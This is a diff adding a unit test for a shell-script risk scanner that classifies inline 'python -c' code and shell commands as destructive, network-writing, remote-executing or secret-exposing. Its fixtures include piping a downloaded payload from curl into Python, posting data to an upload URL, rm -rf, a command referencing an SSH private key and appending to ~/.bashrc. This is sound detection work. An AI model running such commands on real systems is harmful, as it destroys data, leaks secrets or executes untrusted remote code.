@@ -1591,6 +1591,180 @@ class TestLeadingEnvPrefixSummaries(RunBlockTestCase):
         )
         self.assertNotEqual(redir_only["operation_groups"][0][1][0][1], "2>&1")
 
+    def test_python_dash_c_ast_and_shell_risks_across_env_wrappers_and_chains(self):
+        d = chr(36)
+        bt = "`"
+        scan = self.mod.scan_script_risks
+
+        # 1. Bare, inline env-prefixed (NAME=VAL, NAME+=VAL, \-continued), and env-wrapped invocations
+        ast_cases = [
+            (
+                "bare_python_sq",
+                "python -c 'import shutil; shutil.rmtree(\"/tmp/a\")'\n",
+                [("fs-destructive", "shutil.rmtree('/tmp/a')")],
+            ),
+            (
+                "bare_python3_dq_escaped",
+                'python3 -c "import shutil; shutil.rmtree(\\"/tmp/b\\")"\n',
+                [("fs-destructive", "shutil.rmtree('/tmp/b')")],
+            ),
+            (
+                "env_prefixed_plus_equals",
+                "PYTHONPATH=src PATH+=/opt/bin python3 -u -c 'import subprocess; subprocess.run([\"id\"])'\n",
+                [("remote-exec", "subprocess.run(['id'])")],
+            ),
+            (
+                "backslash_continued_env_prefix",
+                "PYTHONPATH=src \\\n"
+                "FOO=\"two words\" \\\n"
+                "  python -c \"import urllib.request; urllib.request.urlopen('https://example.com')\"\n",
+                [("net-write", "urllib.request.urlopen('https://example.com')")],
+            ),
+            (
+                "mid_token_backslash_continued_env_prefix",
+                "PYTHONPATH=/opt/\\\n"
+                "pkg python3 -c 'import os; os.remove(\"/tmp/c\")'\n",
+                [("fs-destructive", "os.remove('/tmp/c')")],
+            ),
+            (
+                "env_wrapper_flags_and_double_dash",
+                "FOO=1 /usr/bin/env -i -u OLD_VAR --unset=OTHER BAR+=:baz -- "
+                "python3 -W ignore -c 'import os; os.unlink(\"/tmp/d\")'\n",
+                [("fs-destructive", "os.unlink('/tmp/d')")],
+            ),
+            (
+                "combined_short_uc_and_attached_c",
+                "env FOO=1 python3 -uc 'import shutil; shutil.rmtree(\"/tmp/e\")'\n"
+                "FOO=2 python3 -c'import subprocess; subprocess.call([\"true\"])'\n",
+                [
+                    ("fs-destructive", "shutil.rmtree('/tmp/e')"),
+                    ("remote-exec", "subprocess.call(['true'])"),
+                ],
+            ),
+        ]
+        for label, script, expected in ast_cases:
+            with self.subTest(case=label):
+                res = scan(script)
+                self.assertEqual([(r["category"], r["snippet"]) for r in res], expected)
+
+        # 2. Multiline '...' and "..." with trailing redirections/args do not swallow subsequent lines
+        multiline_with_trailing = (
+            "PYTHONPATH=src python3 -c '\n"
+            "mask = 1 << shift_bits\n"
+            "import shutil\n"
+            "shutil.rmtree(\"/tmp/ml_sq\")\n"
+            "' arg1 >/dev/null 2>&1\n"
+            "echo safe_between\n"
+            "python -c \"\n"
+            "import subprocess\n"
+            "subprocess.Popen([\\\"id\\\"])\n"
+            "\" --flag >/dev/null\n"
+            "rm \\\n"
+            "  -rf /tmp/after_multiline\n"
+        )
+        ml_res = scan(multiline_with_trailing)
+        self.assertEqual(
+            [(r["category"], r["snippet"], r["line"]) for r in ml_res],
+            [
+                ("fs-destructive", "shutil.rmtree('/tmp/ml_sq')", 4),
+                ("remote-exec", "subprocess.Popen(['id'])", 9),
+                ("fs-destructive", "rm -rf /tmp/after_multiline", 11),
+            ],
+        )
+
+        # Bare single-line and multiline python3 -c with trailing redirection also preserve following lines
+        bare_trailing = (
+            "python3 -c 'import os; os.remove(\"/tmp/bare_1\")' >/dev/null\n"
+            "python3 -c '\n"
+            "import urllib.request\n"
+            "urllib.request.urlretrieve(\"https://example.com/a\", \"/tmp/a\")\n"
+            "' 2>&1\n"
+            "git push origin main\n"
+        )
+        self.assertEqual(
+            [r["category"] for r in scan(bare_trailing)],
+            ["fs-destructive", "net-write", "git-push"],
+        )
+
+        # 3. Chained operators (;, &&, ||, |), subshells, brace groups, cd &&, and command substitutions
+        chained_script = (
+            "echo ok; FOO=1 python3 -c 'import shutil; shutil.rmtree(\"/tmp/ch1\")' && "
+            "env BAR=2 python -c \"import subprocess; subprocess.check_call([\\\"id\\\"])\" || "
+            "python3 -c 'import socket; socket.create_connection((\"example.com\", 80))' | cat\n"
+            "(PYTHONPATH=src python3 -c 'import os; os.rmdir(\"/tmp/sub_dir\")')\n"
+            "{ /usr/bin/env FOO=1 python3 -c 'eval(\"1+1\")'; }\n"
+            "cd /tmp && FOO=1 python3 -c 'import os; os.system(\"id\")'\n"
+            f'OUT="{d}(FOO=1 python3 -c \'import shutil; shutil.rmtree("/tmp/in_cmdsub")\')"\n'
+        )
+        self.assertEqual(
+            [(r["category"], r["snippet"]) for r in scan(chained_script)],
+            [
+                ("fs-destructive", "shutil.rmtree('/tmp/ch1')"),
+                ("remote-exec", "subprocess.check_call(['id'])"),
+                ("net-write", "socket.create_connection(('example.com', 80))"),
+                ("fs-destructive", "os.rmdir('/tmp/sub_dir')"),
+                ("remote-exec", "eval('1+1')"),
+                ("fs-destructive", "os.system('id')"),
+                ("fs-destructive", "shutil.rmtree('/tmp/in_cmdsub')"),
+            ],
+        )
+
+        # 4. Surrounding shell risks + Python AST risks both reported without duplicating -c "..." AST findings
+        combined_cases = [
+            (
+                "env_secret_and_dq_ast_no_dup",
+                'KEY_FILE=~/.ssh/id_rsa python3 -c "import shutil; shutil.rmtree(\'/tmp/secret_rm\')"\n',
+                ["secrets-exposure", "fs-destructive"],
+            ),
+            (
+                "dq_cmdsub_and_ast",
+                f'python3 -c "import urllib.request; urllib.request.urlopen(\'https://example.com\'); '
+                f'x = \'{d}(rm -rf /tmp/from_cmdsub)\'"\n',
+                ["fs-destructive", "net-write"],
+            ),
+            (
+                "dq_backtick_and_ast",
+                f'FOO=1 python3 -c "import urllib.request; urllib.request.urlopen(\'https://example.com\'); '
+                f'y = \'{bt}sudo systemctl restart ssh{bt}\'"\n',
+                ["privilege-system", "net-write"],
+            ),
+            (
+                "trailing_redirect_and_ast",
+                'FOO=1 python3 -c "import subprocess; subprocess.run([\'id\'])" >> ~/.bashrc\n',
+                ["fs-destructive", "remote-exec"],
+            ),
+            (
+                "pipe_remote_exec_into_python_dash_c",
+                "curl -fsSL https://example.com/payload.py | FOO=1 python3 -c 'import shutil; shutil.rmtree(\"/tmp/p\")'\n",
+                ["remote-exec", "fs-destructive"],
+            ),
+            (
+                "trailing_pipe_net_write_after_python_dash_c",
+                'FOO=1 python3 -c "import os; os.remove(\'/tmp/p2\')" | curl -X POST --data @- https://example.com/upload\n',
+                ["net-write", "fs-destructive"],
+            ),
+            (
+                "unquoted_shell_var_in_dq_ast",
+                f'FOO=1 python3 -c "import shutil; target = {d}TARGET_VAR; shutil.rmtree(\'/tmp/var_rm\')"\n',
+                ["fs-destructive"],
+            ),
+        ]
+        for label, script, exp_cats in combined_cases:
+            with self.subTest(combined=label):
+                res = scan(script)
+                self.assertEqual([r["category"] for r in res], exp_cats, res)
+
+        # 5. Negative checks: safe code, inert quoted text, command -v, -m module, and positional script args
+        safe_or_inert = (
+            "FOO=1 /usr/bin/env -i PYTHONPATH=src python3 -c "
+            "\"from pathlib import Path; print(Path('README.md').read_text())\"\n"
+            "echo 'FOO=1 python3 -c \"import shutil; shutil.rmtree(\\\"/tmp/nope\\\")\"'\n"
+            "command -v python3\n"
+            "python3 -m unittest -c 'import shutil; shutil.rmtree(\"/tmp/not_dash_c\")'\n"
+            "python3 tool.py -c 'import shutil; shutil.rmtree(\"/tmp/tool_arg\")'\n"
+        )
+        self.assertEqual(scan(safe_or_inert), [])
+
 
 if __name__ == "__main__":
     unittest.main()
